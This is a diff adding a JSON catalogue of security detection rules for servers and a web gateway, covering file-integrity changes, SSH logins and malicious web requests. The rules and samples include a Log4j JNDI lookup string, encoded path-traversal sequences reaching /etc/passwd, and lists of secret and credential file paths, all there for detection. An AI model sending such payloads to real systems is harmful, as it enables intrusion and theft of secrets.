+   "what": "A new file is in a capture folder of Dionaea, Cowrie or ADBHoney. The honeypots use the hash as the file name, so a file that came before makes no new event. Files with another name, such as temporary files, do not match.",
+   "blind": "The event has no source address, so look for the session in the honeypot log.",
+   "techniques": [
+    "T1105"
+   ],
+   "logic": "source:\n  wazuh.integration.name: wazuh-fim\n  event.action: created\nfolder:\n  file.path|re: tpotce.data.(dionaea.binaries|cowrie.downloads|adbhoney.downloads).[0-9a-f]{32}([0-9a-f]{32})?([.]raw)?$\ncondition: source and folder",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"added\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/home/user/tpotce/data/dionaea/binaries/d41d8cd98f00b204e9800998ecf8427e\",\"mode\":\"realtime\"}}}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "cbd8939c-8758-4810-8b3f-c2a5b46470c8",
+   "title": "Server: ld.so.preload changed",
+   "level": "high",
+   "source": "servers",
+   "what": "/etc/ld.so.preload is new or changed. Each program loads the libraries in this file first. Rootkits use it to hide files and processes. Ubuntu and RHEL do not ship the file.",
+   "blind": null,
+   "techniques": [
+    "T1574.006"
+   ],
+   "logic": "selection:\n  wazuh.integration.name: wazuh-fim\n  event.action:\n  - created\n  - modified\n  file.path: /etc/ld.so.preload\ncondition: selection",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"added\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/etc/ld.so.preload\",\"mode\":\"realtime\"}}}",
+   "tests": 1,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "9f463090-5787-4409-8507-13f3964c59c0",
+   "title": "Server: PAM configuration changed",
+   "level": "medium",
+   "source": "servers",
+   "what": "A file in /etc/pam.d or /etc/authselect is new or changed. RHEL 9 keeps the real PAM files in /etc/authselect. One line there can accept any password, or can save each password that a user types.",
+   "blind": null,
+   "techniques": [
+    "T1556.003"
+   ],
+   "logic": "source:\n  wazuh.integration.name: wazuh-fim\n  event.action:\n  - created\n  - modified\n  file.path|startswith:\n  - /etc/pam.d/\n  - /etc/authselect/\nfilter_package:\n  file.path|endswith:\n  - .dpkg-new\n  - .dpkg-old\n  - .dpkg-dist\n  - .dpkg-tmp\n  - .rpmnew\n  - .rpmsave\nfilter_rpm:\n  file.path|re: '[;][0-9a-f]{8}$'\ncondition: source and not filter_package and not filter_rpm",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"modified\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/etc/pam.d/common-auth\",\"mode\":\"realtime\"}}}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "4a396889-ff4e-4e83-960c-cd31a4288813",
+   "title": "Server: SSH login from a public address",
+   "level": "high",
+   "source": "servers",
+   "what": "The SSH server accepted a login from an address outside the private ranges. These servers get SSH through the VPN or the local network only.",
+   "blind": null,
+   "techniques": [
+    "T1078",
+    "T1133"
+   ],
+   "logic": null,
+   "sample": "Dec 28 03:14:15 server sshd-session[2201]: Accepted publickey for example from 198.51.100.23 port 51234 ssh2: ED25519 SHA256:ExampleFingerprintForTestsOnly",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "31de05eb-2e45-41b3-a618-fcd2a04d7817",
+   "title": "Server: SSH login with a password",
+   "level": "high",
+   "source": "servers",
+   "what": "The SSH server accepted a password. These servers take keys only, so the SSH configuration changed or one server is not hardened.",
+   "blind": null,
+   "techniques": [
+    "T1078"
+   ],
+   "logic": "selection:\n  wazuh.integration.name: system-auth\n  event.action: logged-in\n  process.name:\n  - sshd\n  - sshd-session\n  message|startswith: Accepted password for\ncondition: selection",
+   "sample": "Dec 28 03:14:15 server sshd[2201]: Accepted password for example from 127.0.0.1 port 51234 ssh2",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "0c0a41d9-171c-4b86-87ab-199f14c987df",
+   "title": "Server: SSH login as root",
+   "level": "high",
+   "source": "servers",
+   "what": "The SSH server accepted a login as root. Administrators log in with their own account and use sudo.",
+   "blind": null,
+   "techniques": [
+    "T1078.003"
+   ],
+   "logic": "selection:\n  wazuh.integration.name: system-auth\n  event.action: logged-in\n  process.name:\n  - sshd\n  - sshd-session\n  user.name: root\ncondition: selection",
+   "sample": "Dec 28 03:14:15 server sshd[2201]: Accepted publickey for root from 127.0.0.1 port 51234 ssh2: ED25519 SHA256:ExampleFingerprintForTestsOnly",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "c11936f0-1d44-45d6-833b-9e9a86712751",
+   "title": "Server: sudoers file changed",
+   "level": "high",
+   "source": "servers",
+   "what": "/etc/sudoers or a file in /etc/sudoers.d is new or changed. One line there can give an account root without a password.",
+   "blind": null,
+   "techniques": [
+    "T1548.003"
+   ],
+   "logic": "source:\n  wazuh.integration.name: wazuh-fim\n  event.action:\n  - created\n  - modified\npath:\n- file.path: /etc/sudoers\n- file.path|startswith: /etc/sudoers.d/\nfilter_package:\n  file.path|endswith:\n  - .dpkg-new\n  - .dpkg-old\n  - .dpkg-dist\n  - .dpkg-tmp\n  - .rpmnew\n  - .rpmsave\nfilter_rpm:\n  file.path|re: '[;][0-9a-f]{8}$'\ncondition: source and path and not filter_package and not filter_rpm",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"added\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/etc/sudoers.d/90-example\",\"mode\":\"realtime\"}}}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "ab03a896-7f94-4b8c-9e05-92f78baaa67d",
+   "title": "Server: systemd unit created in /etc",
+   "level": "medium",
+   "source": "servers",
+   "what": "A new .service or .timer file is in /etc/systemd. Most packages put their units in /usr/lib/systemd. An administrator, an install script or an attacker can add a unit here.",
+   "blind": null,
+   "techniques": [
+    "T1543.002"
+   ],
+   "logic": "source:\n  wazuh.integration.name: wazuh-fim\n  event.action: created\n  file.path|startswith:\n  - /etc/systemd/system/\n  - /etc/systemd/user/\ntype:\n  file.path|endswith:\n  - .service\n  - .timer\nfilter_snap:\n  file.path|startswith:\n  - /etc/systemd/system/snap.\n  - /etc/systemd/system/snap-\n  - /etc/systemd/user/snap.\n  - /etc/systemd/user/snap-\nfilter_link:\n  file.path|contains:\n  - .wants/\n  - .requires/\ncondition: source and type and not filter_snap and not filter_link",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"added\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/etc/systemd/system/example.service\",\"mode\":\"realtime\"}}}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "ac21f6aa-63af-473b-8002-767c97214dc2",
+   "title": "Server: user added to a privileged group",
+   "level": "high",
+   "source": "servers",
+   "what": "A user became a member of a group with root power: sudo, wheel, adm, docker, lxd, libvirt, disk or root. A member of docker or lxd can become root on the host.",
+   "blind": null,
+   "techniques": [
+    "T1098"
+   ],
+   "logic": "selection:\n  wazuh.integration.name: system-auth\n  event.action: user-added-to-group\n  group.name:\n  - sudo\n  - wheel\n  - adm\n  - docker\n  - lxd\n  - libvirt\n  - disk\n  - root\ncondition: selection",
+   "sample": "Dec 28 03:14:15 server usermod[3002]: add 'example' to group 'sudo'",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "ddbf45e2-bbdd-4747-8196-38c15a72e5a3",
+   "title": "Gateway: forged sign-in header from a client",
+   "level": "high",
+   "source": "gateway",
+   "what": "A request came in with an X-Authentik-* header. Only the gateway may add this header, after the sign-in. The client tries to look like a signed-in user.",
+   "blind": null,
+   "techniques": [
+    "T1190"
+   ],
+   "logic": "selection:\n  event.dataset: caddy.access\n  event.action: identity-header-from-client\ncondition: selection",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/console/\",\"headers\":{\"User-Agent\":[\"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\"],\"Accept\":[\"*/*\"],\"X-Authentik-Username\":[\"admin\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":302,\"resp_headers\":...",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "2c9c053f-10b5-45d4-83df-a3777147cce7",
+   "title": "Gateway: Log4j lookup string in a request",
+   "level": "medium",
+   "source": "gateway",
+   "what": "The URL, the user agent or the referrer has a Log4j lookup string (CVE-2021-44228) in plain or encoded text, or a nested lookup that hides it.",
+   "blind": null,
+   "techniques": [
+    "T1190"
+   ],
+   "logic": "access:\n  event.dataset: caddy.access\nurl:\n  url.original|re: ([$]|%24)([{]|%7[bB])([jJ][nN][dD][iI]|([$]|%24)([{]|%7[bB]))\nagent:\n  user_agent.original|re: ([$]|%24)([{]|%7[bB])([jJ][nN][dD][iI]|([$]|%24)([{]|%7[bB]))\nreferrer:\n  http.request.referrer|re: ([$]|%24)([{]|%7[bB])([jJ][nN][dD][iI]|([$]|%24)([{]|%7[bB]))\ncondition: access and (url or agent or referrer)",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/\",\"headers\":{\"User-Agent\":[\"${jndi:ldap://test.example.com/a}\"],\"Accept\":[\"*/*\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":200,\"resp_headers\":{\"Server\":[\"Caddy\"]}}",
+   "tests": 6,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "cd873734-20b6-4fe4-a286-caba50c74dd1",
+   "title": "Gateway: path traversal in a URL",
+   "level": "medium",
+   "source": "gateway",
+   "what": "A URL has a step to a parent folder (../), plain or encoded. The client tries to read a file outside the web folder. A browser removes these steps before it sends a request.",
+   "blind": null,
+   "techniques": [
+    "T1190"
+   ],
+   "logic": "access:\n  event.dataset: caddy.access\nstep:\n  url.original|contains:\n  - ../\n  - ..%2f\n  - ..%2F\n  - ..%5c\n  - ..%5C\n  - ..%252f\n  - ..%252F\n  - '%2e%2e/'\n  - '%2E%2E/'\n  - '%2e%2e%2f'\n  - '%2E%2E%2F'\n  - '%2e%2e%5c'\n  - '%252e%252e'\n  - '%c0%ae%c0%ae'\n  - ..%c0%af\n  - ..;/\ncondition: access and step",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/static/../../etc/passwd\",\"headers\":{\"User-Agent\":[\"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\"],\"Accept\":[\"*/*\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":400,\"resp_headers\":{\"Server\":[\"Caddy\"]}}",
+   "tests": 5,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "e711922a-bbf5-4622-b7de-e86653c209c1",
+   "title": "Gateway: PHP or WordPress probe",
+   "level": "low",
+   "source": "gateway",
+   "what": "A client asked for a PHP file or a WordPress path. No app behind this gateway uses PHP, so it is a scan.",
+   "blind": null,
+   "techniques": [
+    "T1595.003"
+   ],
+   "logic": "access:\n  event.dataset: caddy.access\nphp:\n  url.path|endswith:\n  - .php\n  - .php7\n  - .phtml\nwordpress:\n  url.path|contains:\n  - /wp-admin\n  - /wp-content/\n  - /wp-includes/\n  - /wp-json/\n  - /wp-login\ncondition: access and (php or wordpress)",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/wp-login.php\",\"headers\":{\"User-Agent\":[\"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\"],\"Accept\":[\"*/*\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":404,\"resp_headers\":{\"Server\":[\"Caddy\"]}}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "21d14d55-78b5-42b2-8f89-2d097fb9a84b",
+   "title": "Gateway: security scanner user agent",
+   "level": "low",
+   "source": "gateway",
+   "what": "The user agent has the name of a scan tool, such as sqlmap, Nikto, Nuclei, Nmap, ZGrab or Gobuster.",
+   "blind": null,
+   "techniques": [
+    "T1595.002"
+   ],
+   "logic": "selection:\n  event.dataset: caddy.access\n  user_agent.original|contains:\n  - sqlmap\n  - Nikto\n  - Nuclei\n  - nuclei\n  - Nmap Scripting Engine\n  - masscan\n  - zgrab\n  - gobuster\n  - feroxbuster\n  - Fuzz Faster U Fool\n  - WPScan\n  - DirBuster\n  - l9explore\n  - CensysInspect\ncondition: selection",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/item?id=1\",\"headers\":{\"User-Agent\":[\"sqlmap/1.8 (https://sqlmap.org)\"],\"Accept\":[\"*/*\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":200,\"resp_headers\":{\"Server\":[\"Caddy\"]}}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "95050863-197a-48f2-ad1e-1a59d8928ae6",
+   "title": "Gateway: secrets file requested",
+   "level": "low",
+   "source": "gateway",
+   "what": "A client asked for a file that holds secrets and that a web server must never send: .env, .git, cloud keys, SSH keys and similar.",
+   "blind": null,
+   "techniques": [
+    "T1552.001"
+   ],
+   "logic": "access:\n  event.dataset: caddy.access\nenv_file:\n  url.path|endswith: /.env\nenv_variant:\n  url.path|contains: /.env.\nother_file:\n  url.path|contains:\n  - /.git/\n  - /.aws/\n  - /.ssh/\n  - /.kube/config\n  - /.docker/config.json\n  - /.htpasswd\n  - /.npmrc\n  - /.svn/\n  - /.vscode/sftp.json\n  - /wp-config.php.\ngitlab_view:\n  url.path|contains:\n  - /-/blob/\n  - /-/raw/\n  - /-/tree/\n  - /-/blame/\n  - /-/commits/\n  - /-/edit/\n  - /-/refs/\nparent_step:\n  url.path|contains:\n  - ..\n  - '%2e'\n  - '%2E'\ncondition: access and (env_file or env_variant or other_file) and (not gitlab_view or parent_step)",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/.env\",\"headers\":{\"User-Agent\":[\"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\"],\"Accept\":[\"*/*\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":404,\"resp_headers\":{\"Server\":[\"Caddy\"]}}",
+   "tests": 9,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "d4d3b514-9ef8-491d-8f27-509ff2f92c04",
+   "title": "Gateway: secrets file served with status 200",
+   "level": "high",
+   "source": "gateway",
+   "what": "The gateway answered a request for a secrets file with status 200. The file possibly left the server. Compare the size with the size of a normal page, then change the secrets.",
+   "blind": null,
+   "techniques": [
+    "T1552.001"
+   ],
+   "logic": "access:\n  event.dataset: caddy.access\n  http.response.status_code: 200\nenv_file:\n  url.path|endswith: /.env\nenv_variant:\n  url.path|contains: /.env.\nother_file:\n  url.path|contains:\n  - /.git/\n  - /.aws/\n  - /.ssh/\n  - /.kube/config\n  - /.docker/config.json\n  - /.htpasswd\n  - /.npmrc\n  - /.svn/\n  - /.vscode/sftp.json\n  - /wp-config.php.\ngitlab_view:\n  url.path|contains:\n  - /-/blob/\n  - /-/raw/\n  - /-/tree/\n  - /-/blame/\n  - /-/commits/\n  - /-/edit/\n  - /-/refs/\nparent_step:\n  url.path|contains:\n  - ..\n  - '%2e'\n  - '%2E'\ncondition: access and (env_file or env_variant or other_file) and (not gitlab_view or parent_step)",
+   "sample": "{\"level\":\"info\",\"ts\":1798427655.926535,\"logger\":\"http.log.access.log0\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"192.0.2.60\",\"remote_port\":\"51234\",\"client_ip\":\"198.51.100.10\",\"proto\":\"HTTP/2.0\",\"method\":\"GET\",\"host\":\"app.example.com\",\"uri\":\"/.env\",\"headers\":{\"User-Agent\":[\"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\"],\"Accept\":[\"*/*\"]},\"tls\":{\"resumed\":false,\"version\":772,\"cipher_suite\":4865,\"proto\":\"h2\",\"server_name\":\"app.example.com\"}},\"bytes_read\":0,\"user_id\":\"\",\"duration\":0.0123,\"size\":512,\"status\":200,\"resp_headers\":{\"Server\":[\"Caddy\"]}}",
+   "tests": 4,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  }
+ ]
+}
